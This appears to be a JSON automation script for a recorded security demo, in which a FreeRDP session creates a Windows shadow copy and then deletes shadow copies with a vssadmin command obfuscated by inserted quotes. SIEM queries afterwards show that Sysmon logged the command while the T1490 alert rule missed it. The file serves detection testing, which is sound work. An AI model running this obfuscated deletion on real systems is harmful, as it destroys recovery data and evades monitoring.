@@ -1,0 +1,156 @@
+{
+ "name": "a4-break",
+ "steps": [
+  {
+   "do": "cue",
+   "label": "Break \u00b7 the intruder again",
+   "text": "A new shadow copy, then removed with the command words broken by quotes"
+  },
+  {
+   "do": "focus",
+   "win": "FreeRDP",
+   "where": "body"
+  },
+  {
+   "do": "wait",
+   "s": 1.2
+  },
+  {
+   "do": "type",
+   "text": "Invoke-CimMethod -ClassName Win32_ShadowCopy -MethodName Create -Arguments @{Volume='C:\\'} | Select-Object ReturnValue, ShadowID"
+  },
+  {
+   "do": "key",
+   "keys": "Return"
+  },
+  {
+   "do": "wait",
+   "s": 6
+  },
+  {
+   "do": "focus",
+   "win": "FreeRDP",
+   "where": "body"
+  },
+  {
+   "do": "wait",
+   "s": 1.2
+  },
+  {
+   "do": "type",
+   "text": "cmd /c 'vssadmin del\"\"ete sha\"dows\" /for=C: /oldest /quiet'"
+  },
+  {
+   "do": "key",
+   "keys": "Return"
+  },
+  {
+   "do": "wait",
+   "s": 4
+  },
+  {
+   "do": "focus",
+   "win": "FreeRDP",
+   "where": "body"
+  },
+  {
+   "do": "wait",
+   "s": 1.2
+  },
+  {
+   "do": "type",
+   "text": "(Get-CimInstance Win32_ShadowCopy | Measure-Object).Count"
+  },
+  {
+   "do": "key",
+   "keys": "Return"
+  },
+  {
+   "do": "wait",
+   "s": 4
+  },
+  {
+   "do": "cue",
+   "label": "Break \u00b7 Sysmon saw it",
+   "text": "The process is in the SIEM, word for word"
+  },
+  {
+   "do": "focus",
+   "win": "Google Chrome",
+   "where": "body"
+  },
+  {
+   "do": "click",
+   "sel": ".ace_editor"
+  },
+  {
+   "do": "js",
+   "expr": "(function(){const t=document.querySelector('.ace_text-input'); if(t){t.focus(); return 'focused'} return 'none'})()"
+  },
+  {
+   "do": "wait",
+   "s": 0.4
+  },
+  {
+   "do": "key",
+   "keys": "ctrl+a BackSpace"
+  },
+  {
+   "do": "type",
+   "text": "index=sysmon host=FS01 EventCode=1 Image=\"*\\\\vssadmin.exe\" earliest=-10m | table _time CommandLine",
+   "speed": 1.4
+  },
+  {
+   "do": "key",
+   "keys": "Return"
+  },
+  {
+   "do": "wait",
+   "s": 8
+  },
+  {
+   "do": "wait",
+   "s": 360
+  },
+  {
+   "do": "cue",
+   "label": "Break \u00b7 and the rule?",
+   "text": "Two schedules later: no shadow-copy alert for it",
+   "status": "MISSED"
+  },
+  {
+   "do": "focus",
+   "win": "Google Chrome",
+   "where": "body"
+  },
+  {
+   "do": "click",
+   "sel": ".ace_editor"
+  },
+  {
+   "do": "js",
+   "expr": "(function(){const t=document.querySelector('.ace_text-input'); if(t){t.focus(); return 'focused'} return 'none'})()"
+  },
+  {
+   "do": "wait",
+   "s": 0.4
+  },
+  {
+   "do": "key",
+   "keys": "ctrl+a BackSpace"
+  },
+  {
+   "do": "type",
+   "text": "index=rasd_alerts earliest=-8m detection=\"T1490*\" | table _time detection alert_hosts result_count",
+   "speed": 1.4
+  },
+  {
+   "do": "key",
+   "keys": "Return"
+  },
+  {
+   "do": "wait",
+   "s": 10
+  }
+ ]
+}
